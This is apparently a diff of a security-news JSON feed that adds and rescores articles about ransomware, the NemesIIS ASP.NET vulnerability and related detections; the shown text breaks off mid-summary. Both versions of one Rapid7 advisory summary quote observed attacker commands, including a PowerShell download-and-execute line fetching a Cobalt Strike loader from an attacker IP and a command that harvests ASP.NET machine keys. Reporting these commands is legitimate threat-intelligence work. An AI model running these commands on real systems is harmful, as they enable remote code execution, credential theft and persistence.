@@ -1,6 +1,62 @@
 [
   {
     "ai_relevance": "none",
+    "canonical_url": "https://www.bleepingcomputer.com/news/security/police-seize-chaos-ransomware-sites-confirm-link-to-blacksuit/",
+    "cves": [],
+    "document_form": "single_story",
+    "first_seen_at": "2026-12-12T02:37:03.422558+09:00",
+    "heat_score": 65.0,
+    "permalink_id": "article-url-0d050d0a2e1157bddd6e4c0e",
+    "primary_category": "ransomware",
+    "public_article_id": "url:0d050d0a2e1157bddd6e4c0e",
+    "public_tags": [
+      {
+        "color_family": "red",
+        "key": "ransomware",
+        "label": "Ransomware"
+      }
+    ],
+    "published_at": "2026-12-12T02:09:20+09:00",
+    "published_at_future_suppressed": false,
+    "security_relevance": "primary",
+    "seen_in_kev": false,
+    "source_class": "topic_rss",
+    "source_name": "BleepingComputer",
+    "summary": "In a joint press release on December 8, the Oldenburg Public Prosecutor's Office and the Lower Saxony State Criminal Police Office (LKA) said investigators had continued monitoring the ransomware gang after the July 2025 BlackSuit takedown. [...]",
+    "summary_excerpt": "In a joint press release on December 8, the Oldenburg Public Prosecutor's Office and the Lower Saxony State Criminal Police Office (LKA) said investigators had continued monitoring the ransomware gang after the July 2025 BlackSuit takedown. [...]",
+    "threat_actors": [],
+    "title": "Police seize Chaos ransomware sites, confirm link to BlackSuit"
+  },
+  {
+    "ai_relevance": "none",
+    "canonical_url": "https://www.elastic.co/security-labs/blog/linux-ransomware-protection-yara-memory-scanning",
+    "cves": [],
+    "document_form": "single_story",
+    "first_seen_at": "2026-12-12T02:53:47.798401+09:00",
+    "heat_score": 65.0,
+    "permalink_id": "article-url-ccd590ac58ed39482888b1b3",
+    "primary_category": "ransomware",
+    "public_article_id": "url:ccd590ac58ed39482888b1b3",
+    "public_tags": [
+      {
+        "color_family": "red",
+        "key": "ransomware",
+        "label": "Ransomware"
+      }
+    ],
+    "published_at": "2026-12-12T01:45:00+09:00",
+    "published_at_future_suppressed": false,
+    "security_relevance": "primary",
+    "seen_in_kev": false,
+    "source_class": "topic_rss",
+    "source_name": "Elastic Security Blog",
+    "summary": "Elastic Defend now detects encryptors nobody has seen before on your Linux servers, and lets you turn what your team learns from one incident into a memory detection that runs across the fleet.",
+    "summary_excerpt": "Elastic Defend now detects encryptors nobody has seen before on your Linux servers, and lets you turn what your team learns from one incident into a memory detection that runs across the fleet.",
+    "threat_actors": [],
+    "title": "Two new ways Elastic Defend protects endpoints: Linux ransomware behavior blocking and custom YARA memory scanning"
+  },
+  {
+    "ai_relevance": "none",
     "canonical_url": "https://therecord.media/passport-systems-breached-hacked-researcher-eaton-zveare",
     "cves": [],
     "document_form": "single_story",
@@ -26,6 +82,46 @@
     "summary_excerpt": "Researcher Eaton Zveare breached the passport systems of six countries and posted information about the vulnerabilities he exploited, as well as redacted images from celebrities' and politicians' passports.",
     "threat_actors": [],
     "title": "Vulnerabilities in six countries’ immigration systems allow broad access to passports"
+  },
+  {
+    "ai_relevance": "material",
+    "canonical_url": "https://www.rapid7.com/blog/post/ra-exploit-agnostic-webshell-detections-how-rapid7-caught-nemesiis-cve-2026-142748-on-day-zero/",
+    "cves": [
+      "CVE-2026-142748"
+    ],
+    "document_form": "single_story",
+    "first_seen_at": "2026-12-12T02:54:10.944962+09:00",
+    "heat_score": 75.0,
+    "permalink_id": "article-url-e220a79c9f1f8f1a1b297b38",
+    "primary_category": "ai_security",
+    "public_article_id": "url:e220a79c9f1f8f1a1b297b38",
+    "public_tags": [
+      {
+        "color_family": "cyan",
+        "key": "ai_security",
+        "label": "AI Security"
+      },
+      {
+        "color_family": "cyan",
+        "key": "agentic_security",
+        "label": "Agentic Security"
+      },
+      {
+        "color_family": "neutral",
+        "key": "cve",
+        "label": "Vulnerability"
+      }
+    ],
+    "published_at": "2026-12-12T01:27:18+09:00",
+    "published_at_future_suppressed": false,
+    "security_relevance": "primary",
+    "seen_in_kev": false,
+    "source_class": "topic_rss",
+    "source_name": "Rapid7 Blog",
+    "summary": "Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 (NemesIIS), a critical unauthenticated remote code execution vulnerability affecting ASP.NET on Microsoft .NET Framework (CVSSv3.1 9.8, CWE-94). Following reports of in-the-wild exploitation on December 9 and its addition to the CISA Known Exploited Vulnerabilities (KEV) catalog, Rapid7 observed active exploitation across customer environments. Rapid7’s existing behavioral detections identified and escalated this activity from day zero without requiring CVE-specific rule updates. Across more than 80 customer incidents, detections including Webshell - Discovery and User Enumeration , Webshell - IIS Spawns CMD For Reconnaissance , and Webshell - Commands Launched by Webserver surfaced post-exploitation activity immediately following initial payload execution. (For full vulnerability details, affected product matrices, mitigation guidance, and indicators of compromise, refer to Rapid7’s Emergent Threat Response advisory on CVE-2026-142748.) Detection strategy Vulnerability disclosures and exploit chains evolve rapidly, yet post-exploitation tradecraft on compromised web servers remains consistent. Rather than relying solely on exploit-specific signatures or dynamic indicators of compromise (IOCs), Rapid7’s Threat Intelligence and Detection Engineering (TIDE) team anchors detection logic on web server processes spawning unexpected child shells and executing follow-on reconnaissance, staging, or external callback actions. Because these rules evaluate attacker behavior after code execution is achieved, detection coverage is already active when newly disclosed remote code execution vulnerabilities emerge. Across both Windows and Linux environments, TIDE also focuses on modeling scripted and AI-assisted attacker tradecraft. Threat actors increasingly leverage large language models (LLMs) and automated tooling to execute rapid, structured post-exploitation commands immediately after gaining a foothold. To detect these workflows without relying on static command strings, TIDE engineers multi-stage composite rules that correlate initial access with behavioral indicators such as automated command output delimiters, temporary-directory staging, host and SSH enumeration, credential harvesting, and out-of-band webhook or DNS callbacks. Technical analysis During the initial wave of NemesIIS exploitation, Rapid7 observed threat actors executing immediate command-line reconnaissance from compromised IIS worker processes ( w3wp.exe ) to verify code execution, inspect privilege context, and map network reachability. Three behavioral detections accounted for the majority of high-confidence escalations. Anchoring on the web server process boundary Under normal operation, web server processes such as w3wp.exe , httpd.exe , nginx.exe , apache , tomcat , and coldfusion.exe serve HTTP requests within their application runtime and rarely spawn interactive command interpreters ( cmd.exe , powershell.exe , pwsh.exe ) or standalone system discovery utilities. Scoping detection logic to child processes originating from web server parents filters out routine administrative activity while maintaining coverage across common web stacks. Webshell - Discovery and User Enumeration Immediately after achieving remote code execution, automated exploitation frameworks and human operators run local discovery commands to confirm execution and evaluate user privileges. During NemesIIS intrusions, Rapid7 observed threat actors executing whoami commands wrapped in custom output delimiters (such as cmd /c whoami&echo RCE: and NEMESIIS-RCE: ) directly from the web application context. Webshell - Discovery and User Enumeration monitors Windows web server processes ( w3wp.exe , apache , tomcat , nginx.exe , httpd.exe , coldfusion.exe ) spawning command shells ( cmd.exe , powershell.exe , pwsh.exe ) or native discovery binaries ( whoami.exe , quser.exe ) to execute situational awareness commands: Identity and active session checks: Execution of whoami or quser to determine current privilege levels and logged-on user sessions. Local and domain account enumeration: Invocations of net or net1 querying local or domain users and administrative groups ( net user , net group , administrators , /domain ). Host and OS profiling: PowerShell invocations running systeminfo to inspect operating system build details and patch levels. Webshell - IIS Spawns CMD For Reconnaissance Where broad web server rules cover multiple server daemons, Webshell - IIS Spawns CMD For Reconnaissance targets IIS-specific post-exploitation behavior in which w3wp.exe spawns cmd.exe to map network interfaces, shares, or local IIS configuration: Network and host mapping: Command lines invoking ipconfig , whoami , or ping to verify local network interfaces and internal connectivity. Share and domain discovery: Execution of net view , net share , net computer , net config , or net user (excluding administrative account modification flags) to enumerate accessible network resources. IIS configuration inspection: Invocations of appcmd.exe from w3wp.exe to inspect application pools, sites, or bindings, while excluding routine maintenance operations such as application pool recycling or standard site listing. Webshell - Network Utility Launched by Web Server During early exploitation waves of newly disclosed vulnerabilities, threat actors and scanning frameworks frequently use native network utilities as low-friction proof-of-execution checks and out-of-band (OOB) validation mechanisms. Webshell - Network Utility Launched by Web Server detects Windows web server processes launching ping or nslookup via the command line. In the wild, payloads commonly invoke nslookup against actor-controlled domains to confirm blind remote code execution via DNS queries, or ping to verify egress and internal lateral reachability. Detection rule Parent process scope Targeted post-exploitation behavior Webshell - Discovery and User Enumeration w3wp.exe , apache , tomcat , nginx.exe , httpd.exe , coldfusion.exe Privilege, session, domain group, and OS profiling ( whoami , quser , net user/group , systeminfo ) Webshell - IIS Spawns CMD For Reconnaissance w3wp.exe spawning cmd.exe Network and share enumeration ( ipconfig , net view/share/computer ) and non-routine appcmd.exe inspection Webshell - Network Utility Launched by Web Server w3wp.exe , apache , tomcat , nginx.exe , httpd.exe , coldfusion.exe Out-of-band DNS callbacks and reachability probing ( nslookup , ping ) Rapid7 customers InsightIDR and Managed Detection and Response InsightIDR and Managed Detection and Response customers receive out-of-the-box behavioral detection coverage across Windows and Linux web environments. Rapid7 recommends installing the Insight Agent on all applicable internet-facing web servers to ensure full visibility into process creation telemetry, alongside applying Microsoft’s security updates for CVE-2026-142748. Active behavioral WebShell detections deployed across customer environments include: Windows OS Webshell - Discovery and User Enumeration Webshell - IIS Spawns CMD For Reconnaissance Webshell - Network Utility Launched by Web Server WebShell - Suspicious Execution with Webhook DNS Callback Webshell - Commands Launched by Webserver Linux OS WebShell - AI Smells Post-Exploitation WebShell - Java Staging and Post-Exploitation WebShell - Linux Reconnaissance and Network Discovery WebShell - System Enumeration and Credential Harvesting",
+    "summary_excerpt": "Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 (NemesIIS), a critical unauthenticated remote code execution vulnerability affecting ASP.NET on Microsoft .NET Framework (CVSSv3.1 9.8, CWE-94). Following reports of in-the-wild exploitation on December 9 and its addition to the CISA Known Exploited Vulnerabilities (KEV) catalog, Rapid7 observed active exploitation across customer environments. Rapid7’s existing behavioral detections identified and escalated this activity from day zero without requiring CVE-specific rule updates. Across more than 80 custo",
+    "threat_actors": [],
+    "title": "Exploit-Agnostic WebShell Detections: How Rapid7 Caught NemesIIS (CVE-2026-142748) on Day Zero"
   },
   {
     "ai_relevance": "none",
@@ -80,6 +176,39 @@
     "title": "Nestlé confirms hackers accessed employee, consumer, and partner data"
   },
   {
+    "ai_relevance": "primary",
+    "canonical_url": "https://www.cybersecuritydive.com/news/ibm-aws-team-quantum-risk-prep-agentic-ai/877081/",
+    "cves": [],
+    "document_form": "single_story",
+    "first_seen_at": "2026-12-12T02:22:30.582472+09:00",
+    "heat_score": 45.0,
+    "permalink_id": "article-url-b90cfa3ddf913c34dee7d616",
+    "primary_category": "ai_security",
+    "public_article_id": "url:b90cfa3ddf913c34dee7d616",
+    "public_tags": [
+      {
+        "color_family": "cyan",
+        "key": "ai_security",
+        "label": "AI Security"
+      },
+      {
+        "color_family": "cyan",
+        "key": "agentic_security",
+        "label": "Agentic Security"
+      }
+    ],
+    "published_at": "2026-12-12T01:00:00+09:00",
+    "published_at_future_suppressed": false,
+    "security_relevance": "material",
+    "seen_in_kev": false,
+    "source_class": "topic_rss",
+    "source_name": "Cybersecurity Dive",
+    "summary": "The IBM AWS Transformation Group combines expert teams to help deploy AI and spot post-quantum vulnerabilities, the latest in a wave of vendor-led FDE offerings.",
+    "summary_excerpt": "The IBM AWS Transformation Group combines expert teams to help deploy AI and spot post-quantum vulnerabilities, the latest in a wave of vendor-led FDE offerings.",
+    "threat_actors": [],
+    "title": "IBM, AWS team up to offer quantum risk prep, agentic AI support"
+  },
+  {
     "ai_relevance": "none",
     "canonical_url": "https://blog.cloudflare.com/pq-your-domain/",
     "cves": [],
@@ -128,6 +257,34 @@
     "summary_excerpt": "Jamie Raskin tears into director Kash Patel for litany of failures related to cybersecurity and broader conduct",
     "threat_actors": [],
     "title": "ShinyHunters FBI data raid affected 100,000+ people, congressman reveals"
+  },
+  {
+    "ai_relevance": "none",
+    "canonical_url": "https://www.cybersecuritydive.com/news/microsoft-vulnerability-besieged-system-IIS/877080/",
+    "cves": [],
+    "document_form": "single_story",
+    "first_seen_at": "2026-12-12T02:22:30.762802+09:00",
+    "heat_score": 65.0,
+    "permalink_id": "article-url-fc972958d91db9f1ebff7a44",
+    "primary_category": "vulnerability",
+    "public_article_id": "url:fc972958d91db9f1ebff7a44",
+    "public_tags": [
+      {
+        "color_family": "neutral",
+        "key": "vulnerability",
+        "label": "Vulnerability"
+      }
+    ],
+    "published_at": "2026-12-12T00:31:58+09:00",
+    "published_at_future_suppressed": false,
+    "security_relevance": "primary",
+    "seen_in_kev": false,
+    "source_class": "topic_rss",
+    "source_name": "Cybersecurity Dive",
+    "summary": "Thousands of organizations were already scrambling to contain fallout from NemesIIS. Now they have another problem to address.",
+    "summary_excerpt": "Thousands of organizations were already scrambling to contain fallout from NemesIIS. Now they have another problem to address.",
+    "threat_actors": [],
+    "title": "Microsoft discloses another vulnerability in widely used besieged system"
   },
   {
     "ai_relevance": "none",
@@ -708,7 +865,7 @@
     "cves": [],
     "document_form": "single_story",
     "first_seen_at": "2026-12-11T21:22:05.689572+09:00",
-    "heat_score": 65.0,
+    "heat_score": 58.5,
     "permalink_id": "article-url-498bc7d2f8719eaf9676750b",
     "primary_category": "incident",
     "public_article_id": "url:498bc7d2f8719eaf9676750b",
@@ -736,7 +893,7 @@
     "cves": [],
     "document_form": "single_story",
     "first_seen_at": "2026-12-11T22:07:21.937813+09:00",
-    "heat_score": 45.0,
+    "heat_score": 40.5,
     "permalink_id": "article-url-b10b9e0bf4483500be95b576",
     "primary_category": "other",
     "public_article_id": "url:b10b9e0bf4483500be95b576",
@@ -758,7 +915,7 @@
     "cves": [],
     "document_form": "single_story",
     "first_seen_at": "2026-12-11T20:52:08.083174+09:00",
-    "heat_score": 45.0,
+    "heat_score": 40.5,
     "permalink_id": "article-url-a62c4f991cf97b555b9d0e08",
     "primary_category": "other",
     "public_article_id": "url:a62c4f991cf97b555b9d0e08",
@@ -780,7 +937,7 @@
     "cves": [],
     "document_form": "single_story",
     "first_seen_at": "2026-12-11T20:22:32.419018+09:00",
-    "heat_score": 65.0,
+    "heat_score": 58.5,
     "permalink_id": "article-url-bc43b216c00a58f8469adff7",
     "primary_category": "vulnerability",
     "public_article_id": "url:bc43b216c00a58f8469adff7",
@@ -808,7 +965,7 @@
     "cves": [],
     "document_form": "single_story",
     "first_seen_at": "2026-12-12T01:07:20.091188+09:00",
-    "heat_score": 65.0,
+    "heat_score": 58.5,
     "permalink_id": "article-url-530a9a31eea74b101d463a9f",
     "primary_category": "other",
     "public_article_id": "url:530a9a31eea74b101d463a9f",
@@ -3981,7 +4138,7 @@
     "cves": [],
     "document_form": "single_story",
     "first_seen_at": "2026-12-11T02:37:04.237348+09:00",
-    "heat_score": 40.5,
+    "heat_score": 32.4,
     "permalink_id": "article-url-5a6cbae676f306614d9023fa",
     "primary_category": "threat_report",
     "public_article_id": "url:5a6cbae676f306614d9023fa",
@@ -4011,7 +4168,7 @@
     ],
     "document_form": "single_story",
     "first_seen_at": "2026-12-11T02:37:05.357531+09:00",
-    "heat_score": 67.5,
+    "heat_score": 54.0,
     "permalink_id": "article-url-2ae754d780f21b5551cbd949",
     "primary_category": "vulnerability",
     "public_article_id": "url:2ae754d780f21b5551cbd949",
@@ -4039,7 +4196,7 @@
     "cves": [],
     "document_form": "single_story",
     "first_seen_at": "2026-12-11T03:09:04.609860+09:00",
-    "heat_score": 58.5,
+    "heat_score": 46.8,
     "permalink_id": "article-url-b6e357f83d2a39351df28c03",
     "primary_category": "vulnerability",
     "public_article_id": "url:b6e357f83d2a39351df28c03",
@@ -4067,7 +4224,7 @@
     "cves": [],
     "document_form": "single_story",
     "first_seen_at": "2026-12-11T02:22:40.687134+09:00",
-    "heat_score": 58.5,
+    "heat_score": 46.8,
     "permalink_id": "article-url-8fa6a0a9720d425c383f51da",
     "primary_category": "incident",
     "public_article_id": "url:8fa6a0a9720d425c383f51da",
@@ -16846,7 +17003,7 @@
     "seen_in_kev": false,
     "source_class": "topic_rss",
     "source_name": "Rapid7 Blog",
-    "summary": "Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 , a critical code injection vulnerability affecting ASP.NET on Microsoft .NET Framework. The vulnerability, dubbed NemesIIS, has a CVSSv3.1 score of 9.8 and is classified as improper control of generation of code ( CWE-94 ). An unauthenticated attacker can send a specially crafted HTTP request to an affected application that uses ASP.NET runtime compilation, and execute code with the permissions of the web application, without user interaction. CVE-2026-142748 was added to CISA KEV on December 9, 2026. The issue is in the ASP.NET runtime compilation pipeline rather than a specific application. Microsoft notes that third-party applications and frameworks that use this pipeline may also be affected. Microsoft's CVE FAQ states that .NET 5+ and .NET Core are not affected. Searchlight Cyber separately identifies ASP.NET Core as outside the vulnerability's scope. Microsoft's December 8 advisory states that exploitation had not been detected at the time of publication, but assesses future exploitation as more likely. On December 9, GreyNoise reported in-the-wild exploitation, while Previdian and watchTowr reported exploitation attempts. Searchlight Cyber released its full technical analysis after GreyNoise's observation and VulnCheck's publication of proof-of-concept (PoC) material . According to Microsoft , specially crafted characters in a request path can escape compiler directives in source generated during ASP.NET dynamic compilation, enabling unauthenticated remote code execution against vulnerable systems. Given the critical severity, unauthenticated network attack vector, public technical details, and reported exploitation, Rapid7 recommends applying Microsoft’s security updates on an emergency basis, outside of normal patch cycles, and investigating affected internet-facing systems for signs of compromise. On December 9, Rapid7 Intelligence’s Christiaan Beek and Douglas McKee went live to discuss the vulnerability, share what they’ve seen in customer environments, and offer actionable next steps. Watch the replay on LinkedIn here . Rapid7 observed exploitation At all impacted customers, Rapid7 observed the execution of enumeration commands to confirmation exploitation: cmd /c whoami&echo RCE:&set /a <8 digits>-1 cmd /c echo NEMESIIS-RCE:<token>-<HOST>$&whoami Rapid7 observed the threat actors target machine keys on the impacted servers to establish persistence after a patch. Rapid7 observed activity after the execution of the original enumeration commands wherein a request was sent to the target endpoint which was responsible for the enumeration and collection of ASP.NET machine keys, see sample command line below: C:\\Windows\\System32\\cmd.exe /c (echo NEMESIIStzfn900&findstr /s /i /c:machineKey C:\\WINDOWS\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\*.config&echo NEMESIIStzfn901&findstr /s /i /c:machineKey C:\\WINDOWS\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\*.config&echo NEMESIIStzfn902&whoami /user&echo NEMESIIStzfn903® query HKLM\\SOFTWARE\\Microsoft\\ASP.NET\\4.0.30319.0\\AutoGenKeys /s) > C:\\WINDOWS\\TEMP\\o_yvsho6.txt 2>&1 The output file was retrieved and confirmed to hold data such as the SID of the compromised entity, along with the full AutoGenKeyV4 Machine key, which could be used for further exploitation/persistence within the target network. findstr /s /i /c:machineKey C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\*.config reg query HKLM\\SOFTWARE\\Microsoft\\ASP.NET\\4.0.30319.0\\AutoGenKeys /s C:\\Windows\\TEMP\\o_<6 chars>.txt Cobalt Strike deployment In some environments, Rapid7 observed the threat actor execute PowerShell to initiate a connection to a remote server: (IEX ((new-object net.webclient).downloadstring('hxxp[://]38.33.137.165:30858/Wmdrb')) Rapid7 acquired the script and observed an obfuscated loader which is designed to execute a second stage PowerShell script in memory. Rapid7 acquired the second stage payload and determined it to be a shellcode runner - responsible for injecting a Cobalt Strike beacon into the following processes: spawnto_x86 - '%windir%\\\\syswow64\\\\svchost.exe -k wksvc' pawnto_x64 - '%windir%\\\\sysnative\\\\werfault.exe' Rapid7 determined this specific beacon communicates via POST requests to the Command and Control (C2) server: 38[.]33[.1]37[.]165/Swagger/Define/ver2/v4.01/cloud/XLNZ7 and GET requests to 38[.]33[.1]37[.]165/Swagger/Display/ver2/v9.26/cloud/2A8GE using the user agent Mozilla/5.0 (Windows; U; Windows NT 5.1; fr; rv:1.9.2) Gecko/20100115 Firefox/3.6 . The full beacon configuration is available in the Indicators of Compromise (IOC) section of this blog post. Affected products Microsoft’s affected-product matrix includes the following .NET Framework branches, depending on the underlying Windows release: Microsoft .NET Framework 3.5 Microsoft .NET Framework 4.6.2 , 4.7 , 4.7.1 , and 4.7.2 Microsoft .NET Framework 4.8 Microsoft .NET Framework 4.8.1 The supported operating systems listed by Microsoft include Windows 10 versions 1607 , 1809 , 21H2 , and 22H2 ; Windows 11 versions 23H2 , 24H2 , 25H2 , 26H1 , and 26H2 ; and Windows Server 2016 , 2019 , 2022 , and 2025 . An affected .NET Framework version alone does not establish remote reachability; the application must use ASP.NET runtime compilation. Mitigation guidance Microsoft released security updates for CVE-2026-142748 on December 8. Organizations should install the applicable .NET Framework security update on affected Windows and Windows Server systems, then restart those systems. Organizations using third-party ASP.NET-based applications should also obtain an application version that includes the security fix where the vendor supplies one. The applicable update depends on the exact Windows release and installed .NET Framework combination. The following table summarizes Microsoft’s Windows Server update matrix: Windows Server release .NET Framework versions Security update Fixed builds Windows Server 2016 3.5 and 4.6.2 / 4.7 / 4.7.1 / 4.7.2 KB5134786 2.0.50727.8990 and 4.7.4152.0 Windows Server 2016 4.8 KB5137295 4.8.4813.0 Windows Server 2019 3.5 and 4.6.2 / 4.7 / 4.7.1 / 4.7.2 KB5137290 2.0.50727.9077 and 4.7.4152.0 Windows Server 2019 3.5 and 4.8 KB5137289 2.0.50727.9077 and 4.8.4813.0 Windows Server 2022 3.5 and 4.8 KB5137287 2.0.50727.9192 and 4.8.4813.0 Windows Server 2022 3.5 and 4.8.1 KB5137284 2.0.50727.9192 and 4.8.9366.0 Windows Server 2025 3.5 and 4.8.1 KB5137282 2.0.50727.9192 and 4.8.9366.0 Organizations should use Microsoft’s advisory to select updates for Windows client systems and any other affected combinations. Organizations unable to patch immediately should configure the custom rules in Microsoft’s Azure Web Application Firewall guidance for their Azure Front Door, Azure Application Gateway, or Application Gateway for Containers deployment. Select the instructions matching the service and ruleset version. These rules target known exploitation patterns and provide supplementary protection while security updates are deployed; they are not a substitute for patching. For the latest affected-product matrix, security updates, and remediation guidance, refer to Microsoft’s security advisory . Rapid7 customers Exposure Command, Vulnerability Management, and Nexpose Exposure Command, Vulnerability Management, and Nexpose customers can assess exposure to CVE-2026-142748 with authenticated vulnerability checks available in the December 8, 2026 content release. Intelligence Hub Customers leveraging Rapid7’s Intelligence Hub can access Suricata and Sigma detection rules for CVE-2026-142748. InsightIDR and Managed Detection and Response InsightIDR and Managed Detection and Response customers have existing detection coverage through Rapid7's expansive library of detection rules. Rapid7 recommends installing the Insight Agent on all applicable hosts to ensure visibility into suspicious processes and proper detection coverage. The following detection rules are deployed and alerting on activity related to exploitation: Webshell - Discovery and User Enumeration Webshell - Commands Launched by Webserver Webshell - IIS Spawns CMD For Reconnaissance Indicators of compromise IP addresses Threat actor source IP addresses: 38.107.226[.]234 23.166.88[.]228 68.168.29[.]23 67.220.7[.]79 23.166.88[.]28 38.114.120[.]119 38.91.106[.]108 38.75.137[.]171 68.168.29[.]21 23.166.88[.]129 169.197.142[.]15 67.220.73[.]34 38.143.66[.]60 67.220.85[.]202 68.164.5[.]119 38.91.107.[.]112 91.224.92[.]155 211.167.49[.]15 104.248.167[.]239 64.227.29[.]56 Cobalt Strike beacon C2: 38.33.137[.]165 Cobalt Strike config Beacon Version: Cobalt Strike 4.4 Payload Type: windows-beacon_http-reverse_http License ID: 987654321 [C2 & Network] Server: 38.33.137[.]165 Port: 21053 GET URI: /Swagger/Display/ver2/v9.26/cloud/2A8GE POST URI: /Swagger/Define/ver2/v4.01/cloud/XLNZ7 User-Agent: Mozilla/5.0 (Windows; U; Windows NT 5.1; fr; rv:1.9.2) Gecko/20100115 Firefox/3.6 Sleep / Jitter: 3000ms (18% jitter) Max Get Size: 16777854 Proxy Type: 2 (IE settings) [HTTP Traffic Artifacts] GET Headers: Accept: application/xhtml+xml, image/*, application/xml Accept-Language: sv-fi Accept-Encoding: gzip, * Cookie: 8VN_9UCLRGUJLNXY5V9DBPGQ9GRK18AKHEBY=<XOR + NetBIOS uppercase Metadata> POST Headers: Accept: application/json, application/xhtml+xml, application/xml Accept-Language: it Accept-Encoding: identity, br POST Parameter: _SAGVRQVD=<XOR + Base64URL SessionId> [Host & Injection Behavior] SpawnTo (x64): %windir%\\sysnative\\werfault.exe SpawnTo (x86): %windir%\\syswow64\\svchost.exe -k wksvc Inject Perms: PAGE_READWRITE (initial) -> PAGE_EXECUTE_READ (final) Inject Method: NtMapViewOfSection + RtlUserThreadStart / LoadLibraryA Stage Cleanup: Enabled (bStageCleanup = 1) File hashes Wmdrb Sha256: 49802358d111c1e28a9919f50cc3e42f146381ec27bf3135c32035866ff3f377 Sha1: 184c24db0ae29cc0411c4e69675a94f40c16c224 MD5: 46c4c75c8187157b3ba1fdfa649a0ed0 User Agents Nemesiis-cve-2026-142748-weaponized NemesIIS-PoC NemesIIS-Killworld-Go/1.0 NemesIIS-Key-Go/1.0 Updates December 9, 2026 : Initial publication. December 9, 2026 : Added Intelligence Hub coverage. December 9, 2026 : Added the Rapid7 observed exploitation and Indicators of compromise section, added InsightIDR and Managed Detection and Response coverage. December 9, 2026 : Updated Overview section to reflect CVE addition to CISA KEV. December 11, 2026 : Updated IOCs with new IPs and User Agents.",
+    "summary": "Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 , a critical code injection vulnerability affecting ASP.NET on Microsoft .NET Framework. The vulnerability, dubbed NemesIIS, has a CVSSv3.1 score of 9.8 and is classified as improper control of generation of code ( CWE-94 ). An unauthenticated attacker can send a specially crafted HTTP request to an affected application that uses ASP.NET runtime compilation, and execute code with the permissions of the web application, without user interaction. CVE-2026-142748 was added to CISA KEV on December 9, 2026. The issue is in the ASP.NET runtime compilation pipeline rather than a specific application. Microsoft notes that third-party applications and frameworks that use this pipeline may also be affected. Microsoft's CVE FAQ states that .NET 5+ and .NET Core are not affected. Searchlight Cyber separately identifies ASP.NET Core as outside the vulnerability's scope. Microsoft's December 8 advisory states that exploitation had not been detected at the time of publication, but assesses future exploitation as more likely. On December 9, GreyNoise reported in-the-wild exploitation, while Previdian and watchTowr reported exploitation attempts. Searchlight Cyber released its full technical analysis after GreyNoise's observation and VulnCheck's publication of proof-of-concept (PoC) material . According to Microsoft , specially crafted characters in a request path can escape compiler directives in source generated during ASP.NET dynamic compilation, enabling unauthenticated remote code execution against vulnerable systems. Given the critical severity, unauthenticated network attack vector, public technical details, and reported exploitation, Rapid7 recommends applying Microsoft’s security updates on an emergency basis, outside of normal patch cycles, and investigating affected internet-facing systems for signs of compromise. On December 9, Rapid7 Intelligence’s Christiaan Beek and Douglas McKee went live to discuss the vulnerability, share what they’ve seen in customer environments, and offer actionable next steps. Watch the replay on LinkedIn here . Rapid7 observed exploitation At all impacted customers, Rapid7 observed the execution of enumeration commands to confirmation exploitation: cmd /c whoami&echo RCE:&set /a <8 digits>-1 cmd /c echo NEMESIIS-RCE:<token>-<HOST>$&whoami Rapid7 observed the threat actors target machine keys on the impacted servers to establish persistence after a patch. Rapid7 observed activity after the execution of the original enumeration commands wherein a request was sent to the target endpoint which was responsible for the enumeration and collection of ASP.NET machine keys, see sample command line below: C:\\Windows\\System32\\cmd.exe /c (echo NEMESIIStzfn900&findstr /s /i /c:machineKey C:\\WINDOWS\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\*.config&echo NEMESIIStzfn901&findstr /s /i /c:machineKey C:\\WINDOWS\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\*.config&echo NEMESIIStzfn902&whoami /user&echo NEMESIIStzfn903® query HKLM\\SOFTWARE\\Microsoft\\ASP.NET\\4.0.30319.0\\AutoGenKeys /s) > C:\\WINDOWS\\TEMP\\o_yvsho6.txt 2>&1 The output file was retrieved and confirmed to hold data such as the SID of the compromised entity, along with the full AutoGenKeyV4 Machine key, which could be used for further exploitation/persistence within the target network. findstr /s /i /c:machineKey C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\*.config reg query HKLM\\SOFTWARE\\Microsoft\\ASP.NET\\4.0.30319.0\\AutoGenKeys /s C:\\Windows\\TEMP\\o_<6 chars>.txt Cobalt Strike deployment In some environments, Rapid7 observed the threat actor execute PowerShell to initiate a connection to a remote server: (IEX ((new-object net.webclient).downloadstring('hxxp[://]38.33.137.165:30858/Wmdrb')) Rapid7 acquired the script and observed an obfuscated loader which is designed to execute a second stage PowerShell script in memory. Rapid7 acquired the second stage payload and determined it to be a shellcode runner - responsible for injecting a Cobalt Strike beacon into the following processes: spawnto_x86 - '%windir%\\\\syswow64\\\\svchost.exe -k wksvc' pawnto_x64 - '%windir%\\\\sysnative\\\\werfault.exe' Rapid7 determined this specific beacon communicates via POST requests to the Command and Control (C2) server: 38[.]33[.1]37[.]165/Swagger/Define/ver2/v4.01/cloud/XLNZ7 and GET requests to 38[.]33[.1]37[.]165/Swagger/Display/ver2/v9.26/cloud/2A8GE using the user agent Mozilla/5.0 (Windows; U; Windows NT 5.1; fr; rv:1.9.2) Gecko/20100115 Firefox/3.6 . The full beacon configuration is available in the Indicators of Compromise (IOC) section of this blog post. Affected products Microsoft’s affected-product matrix includes the following .NET Framework branches, depending on the underlying Windows release: Microsoft .NET Framework 3.5 Microsoft .NET Framework 4.6.2 , 4.7 , 4.7.1 , and 4.7.2 Microsoft .NET Framework 4.8 Microsoft .NET Framework 4.8.1 The supported operating systems listed by Microsoft include Windows 10 versions 1607 , 1809 , 21H2 , and 22H2 ; Windows 11 versions 23H2 , 24H2 , 25H2 , 26H1 , and 26H2 ; and Windows Server 2016 , 2019 , 2022 , and 2025 . An affected .NET Framework version alone does not establish remote reachability; the application must use ASP.NET runtime compilation. Mitigation guidance Microsoft released security updates for CVE-2026-142748 on December 8. Organizations should install the applicable .NET Framework security update on affected Windows and Windows Server systems, then restart those systems. Organizations using third-party ASP.NET-based applications should also obtain an application version that includes the security fix where the vendor supplies one. The applicable update depends on the exact Windows release and installed .NET Framework combination. The following table summarizes Microsoft’s Windows Server update matrix: Windows Server release .NET Framework versions Security update Fixed builds Windows Server 2016 3.5 and 4.6.2 / 4.7 / 4.7.1 / 4.7.2 KB5134786 2.0.50727.8990 and 